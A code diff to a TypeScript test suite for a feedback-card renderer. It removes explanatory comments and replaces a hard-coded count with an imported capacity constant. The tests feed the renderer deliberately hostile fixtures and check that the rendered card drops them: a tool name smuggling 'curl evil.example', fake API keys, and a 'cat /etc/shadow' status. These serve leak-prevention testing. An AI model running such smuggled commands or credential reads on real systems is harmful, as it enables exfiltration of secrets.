@@ -19,6 +19,7 @@ import {
   signalSummary,
   TRACE_TAIL_ROWS,
 } from "../src/feedback/card.ts";
+import { FRICTION_CAPACITY } from "../src/feedback/observer.ts";
 import type {
   FeedbackEnvironment,
   FrictionEvent,
@@ -26,16 +27,6 @@ import type {
   TraceResult,
   TraceShape,
 } from "../src/feedback/types.ts";
-
-/**
- * The card, and the property that matters more than its wording.
- *
- * The card is the only artefact this package sends off the machine, so these
- * tests are written as an adversary: a trace entry and a signal whose fields are
- * stuffed with a command, a path, a credential, an environment value, a regex,
- * PTY input and command output. Every one of them must be absent from the
- * rendered text, while the allowlisted shape flags survive in order.
- */
 
 const PAYLOADS = [
   "pnpm test --filter private-app",
@@ -64,7 +55,6 @@ function hostileFriction(overrides: Partial<FrictionEvent> = {}): FrictionEvent 
     id: "f1",
     kind: "polling",
     turn: 2,
-    // A tool name the allowlist does not know, carrying a payload.
     tool: "shell_status; curl evil.example",
     summary: "leak sk-live-123",
     evidence: { count: 3, after: "failure", gapMs: 1_200, screenChanged: false },
@@ -83,7 +73,6 @@ function hostileTrace(overrides: Partial<TraceEntry> = {}): TraceEntry {
     hasRegex: true,
     waitMs: 100,
     ids: 2,
-    // None of these keys has an entry in the allowlist.
     command: PAYLOADS[0],
     cwd: PAYLOADS[1],
     env: { OPENAI_API_KEY: PAYLOADS[2] },
@@ -202,8 +191,6 @@ test("result formatting prints only known statuses and enums", () => {
   assert.equal(formatResult({ settled: true }), "settled");
   assert.equal(formatResult({ settled: false }), "no settle");
   assert.equal(formatResult({ isError: true }), "error");
-  // SAFETY: the renderer re-validates every value it prints, so an unknown
-  // status from a hand-edited spool is dropped rather than rendered.
   assert.equal(formatResult({ status: "cat /etc/shadow" } as unknown as TraceResult), "—");
 });
 
@@ -227,7 +214,6 @@ test("a wait's result prints the wait it got, not the wait it asked for", () => 
     }),
     "no settle · wait expired · budgetMs=50000 · clamped · outcomes=0 · still running=1",
   );
-  // SAFETY: a hand-edited spool may carry anything; only bounded numbers print.
   assert.equal(formatResult({ waitedMs: -1, outcomeCount: Number.NaN } as TraceResult), "—");
   assert.equal(formatResult({ patternMatched: true, settled: false, waitedMs: 50000 }), "pattern matched · budgetMs=50000");
   assert.equal(
@@ -402,9 +388,7 @@ test("every signal's own row survives the budget before the tail does", () => {
 
 test("a card holding every signal a turn can produce still prints each anchor", () => {
   const trace = Array.from({ length: 200 }, (_, index) => hostileTrace({ index: index + 1, tool: "bash" }));
-  // The observer caps a session at FRICTION_CAPACITY signals, so one report can
-  // hold this many anchors and still has to show every one of them.
-  const anchors = Array.from({ length: 16 }, (_, position) => 10 + position * 12);
+  const anchors = Array.from({ length: FRICTION_CAPACITY }, (_, position) => 10 + position * 12);
   const frictions = anchors.map((index, position) =>
     hostileFriction({ id: "f" + position, trace: [index] }),
   );
